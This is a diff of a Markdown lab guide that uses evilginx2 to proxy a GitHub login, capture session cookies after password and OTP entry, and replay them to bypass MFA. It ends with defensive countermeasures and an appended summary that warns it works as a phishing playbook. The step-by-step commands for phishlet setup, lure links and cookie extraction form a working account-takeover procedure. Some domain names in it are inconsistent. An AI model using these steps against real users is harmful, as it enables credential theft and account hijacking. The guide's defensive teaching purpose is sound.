@@ -31,10 +31,10 @@ To replicate this laboratory analysis, ensure your environment meets the followi
 
 ### System Package Update
 
-```
+
 sudo apt update &amp;&amp; sudo apt upgrade -y
 
-```
+<img width="951" height="476" alt="image" src="https://github.com/user-attachments/assets/fe73d563-c9cf-420d-914a-17b2bb3e1fec" />
 
 ---
 
@@ -44,13 +44,18 @@ sudo apt update &amp;&amp; sudo apt upgrade -y
 
 Install the security framework and launch developer mode:
 
-```
+
 sudo apt update &amp;&amp; sudo apt install evilginx2 -y
+
 sudo evilginx2 -developer
 
+<img width="953" height="476" alt="image" src="https://github.com/user-attachments/assets/110bd3f1-da2c-4d3f-bac9-0f40621e7bce" />
+
 ```
 
-&gt; 📷 **Screenshot Placeholder 1**: *Terminal window showing framework launch in developer mode.* *(Insert screenshot showing terminal output after starting developer mode)*
+&gt; *Terminal window showing framework launch in developer mode.* *(Insert screenshot showing terminal output after starting developer mode)*
+<img width="953" height="477" alt="image" src="https://github.com/user-attachments/assets/436a1154-68f8-46a8-bdc9-1cb8ac2fdef9" />
+
 
 ### Step 2: Configure Domain &amp; Loopback IP
 
@@ -60,15 +65,18 @@ Define the base domain and point the local listener to your loopback address (`1
 config domain login-account.com
 config ip 127.0.0.1
 
-```
+
 
 ### Step 3: Target Service Profile Binding
 
 Bind the target profile (`github`) to the configured domain and enable the profile:
 
-```
+
 phishlet hostname github login-account.com
 phishlet enable github
+phishlet get-hosts github
+<img width="953" height="477" alt="image" src="https://github.com/user-attachments/assets/b79a8e8f-6b50-47f3-b57b-c9f4f92a0776" />
+
 
 ```
 
@@ -83,15 +91,16 @@ For local lab verification, update `/etc/hosts` to map the target domain and API
 sudo nano /etc/hosts  
 ```
 2. Add the following records:  
-```
-127.0.0.1   login-account.com
-127.0.0.1   api.login-account.com
-127.0.0.1   github.login-account.com
+
+127.0.0.1   login-account.com api.login-account.com github.login-account.com
 
 ```
 3. Save (`Ctrl+O`, `Enter`) and exit (`Ctrl+X`).
 
-&gt; 📷 **Screenshot Placeholder 2**: *Editing /etc/hosts file with nano to map custom-domain.local to 127.0.0.1.*
+&gt; *Editing /etc/hosts file with nano to map custom-domain.local to 127.0.0.1.*
+
+<img width="957" height="479" alt="image" src="https://github.com/user-attachments/assets/fb09405c-0f2c-4d6c-b41d-7df0df1b825d" />
+
 
 ---
 
@@ -101,13 +110,15 @@ sudo nano /etc/hosts
 
 Create a target access link to route test traffic through the local proxy:
 
-```
+
 lures create github
-lures get-url 0
+lures get-url 5
 
-```
+<img width="954" height="478" alt="image" src="https://github.com/user-attachments/assets/0adaadb3-fe1e-4de8-9f4e-3e307fa99d31" />
 
-*Generated Target Link:* `https://login-account.com/auth/login?id=0`
+
+
+*Generated Target Link:* `https://login.account.com/uETpWlRz`
 
 ### Step 2: Target User Authentication Flow
 
@@ -139,16 +150,17 @@ sessions
 
 ```
 
-&gt; 📷 **Screenshot Placeholder 4**: *Terminal output displaying captured sessions with Session ID and captured tokens.*
+&gt; *Terminal output displaying captured sessions with Session ID and captured tokens.*
 
+<img width="956" height="428" alt="image" src="https://github.com/user-attachments/assets/97143f00-2a36-4efc-ae55-9bca602c2c56" />
 
 
 ### Step 2: Extract Cookie Payload
 
-To view the captured session cookies for Session ID `0`:
+To view the captured session cookies for Session ID `5`:
 
 ```
-sessions 0
+sessions 5
 
 ```
 
@@ -173,15 +185,22 @@ To demonstrate session token reuse, the extracted cookies are imported into a cl
 3. Paste the captured JSON cookie string from Step 6.
 4. Click **Import / Save**.
 
-&gt; 📷 **Screenshot Placeholder 5**: *Pasting JSON cookie data into Cookie Editor extension.*
+&gt; *Pasting JSON cookie data into Cookie Editor extension.*
+
+<img width="1064" height="452" alt="image" src="https://github.com/user-attachments/assets/8c9c1389-1f7e-48b1-b08e-c300c02f3078" />
+
+<img width="374" height="267" alt="image" src="https://github.com/user-attachments/assets/c7059699-d29b-4f31-a73e-b39454822264" />
+
+
 
 ### Step 3: Refresh &amp; Account Access Verification
 
 Refresh the browser tab (`F5`). The browser transmits the imported session cookies, successfully granting access to the authenticated user profile (`test2026`) without requiring username, password, or MFA input.
 
-&gt; 📷 **Screenshot Placeholder 6**: *GitHub dashboard successfully accessed via imported session tokens.*
+&gt; *GitHub dashboard successfully accessed via imported session tokens.*
 
----
+<img width="953" height="419" alt="image" src="https://github.com/user-attachments/assets/52045dce-8b5d-4d12-995b-f6dea8a2e66e" />
+
 
 ## 8\. Security Countermeasures &amp; Defensive Engineering
 
@@ -196,11 +215,39 @@ To protect organizational accounts against AiTM session proxy attacks, implement
 
 ## 9\. Technical Reference Summary
 
-| Technical Phase      | Command / Action                    | Primary Objective                      |
-| -------------------- | ----------------------------------- | -------------------------------------- |
-| **Framework Init**   | `sudo evilginx2 -developer`         | Launch local proxy framework           |
-| **Domain Config**    | `config domain custom-domain.local` | Set base demonstration domain          |
-| **Phishlet Enable**  | `phishlet hostname github`          | Activate GitHub service profile        |
-| **Link Creation**    | `lures get-url 0`                   | Generate entry URL                     |
-| **Token Extraction** | `sessions 0`                        | Export captured session cookies        |
-| **Session Replay**   | Cookie Editor -&gt; Import             | Import session tokens to verify bypass |
+| Technical Phase      | Command / Action                    | Primary Objective                            |
+| -------------------- | ----------------------------------- | --------------------------------------       |
+| **Framework Init**   | `sudo evilginx2 -developer`         | Launch local proxy framework                 |
+| **Domain Config**    | `config domain login-account.com` | Set base demonstration domain                  |
+| **Phishlet Enable**  | `phishlet hostname github`          | Activate GitHub service profile              |
+| **Host Verification**| `phishlet get-hosts github`         | List all DNS hostnames the phishlet requires |
+| **Link Creation**    | `lures get-url 5`                   | Generate entry URL                           |
+| **Token Extraction** | `sessions 5`                        | Export captured session cookies              |
+| **Session Replay**   | Cookie Editor -&gt; Import          | Import session tokens to verify bypass       |
+
+Summary: GitHub MFA Session Capture & Security Analysis
+This document is a technical lab guide demonstrating how OTP-based MFA can be bypassed via an Adversary-in-the-Middle (AiTM) reverse proxy — and why origin-bound authentication (FIDO2/WebAuthn) is the real defense.
+
+What it covers, by section
+Section	Content
+1. Executive Summary	OTP-based 2FA is vulnerable to AiTM proxies that relay traffic between user and GitHub, capturing session tokens after successful login. Framed as authorized, isolated-lab research.
+2. Environment Setup	Kali Linux, sudo, evilginx2, Firefox + Cookie Editor extension, nano/vim. Includes apt update && upgrade.
+3. Proxy Setup	Install/launch evilginx2 -developer; set config domain login-account.com; config ip 127.0.0.1; bind GitHub phishlet (phishlet hostname github ..., phishlet enable github).
+4. DNS Resolution	Edit /etc/hosts to map login-account.com, api.login-account.com, github.login-account.com → 127.0.0.1.
+5. Link Generation	lures create github / lures get-url 5 → produces a target URL. Victim opens it in Firefox, accepts the self-signed cert warning, enters credentials + OTP.
+6. Token Interception	sessions lists captured sessions; sessions 5 dumps the JSON cookie payload (user_session, dotcom_user, logged_in).
+7. Session Replay	Clear GitHub cookies in a clean Firefox, import the captured JSON via Cookie Editor, refresh — full account access without password or MFA.
+8. Countermeasures	FIDO2/WebAuthn hardware keys (origin-bound), certificate transparency & lookalike-domain monitoring, conditional access + MDM device compliance, automated session revocation on IP/User-Agent anomalies.
+9. Reference Table	Quick command cheat-sheet mapping each phase to its evilginx2 command and objective.
+Core takeaway
+The attack chain is: proxy the login page → victim authenticates (password + OTP) → proxy captures the post-auth session cookie → cookie replay grants access. The OTP is never "cracked" — it's simply relayed in real time. The only robust mitigation is origin-bound cryptographic authentication (FIDO2/WebAuthn), because a proxy cannot forge a signature bound to the legitimate domain.
+
+⚠️ Important caveat
+Despite the "educational/lab" framing, this is a step-by-step phishing playbook: it names evilginx2 (a credential-harvesting proxy), instructs on registering a lookalike domain, luring a victim to a fake GitHub login, harvesting their session cookies, and replaying them to hijack the account. That is the exact mechanics of real-world account takeover.
+
+Legally, doing this against anyone without explicit written authorization violates the CFAA (US), Nigeria's Cybercrimes Act 2015, the UK Computer Misuse Act, and equivalents worldwide.
+
+Practically, the "...test2026" account and login-account.com suggest a controlled demo — but the same steps work identically against real users.
+
+Defensively, the value is in Section 8: if you're on the blue-team side, treat this as a checklist for why password+OTP is insufficient and push FIDO2 rollout, domain monitoring, and session-anomaly revocation.
+
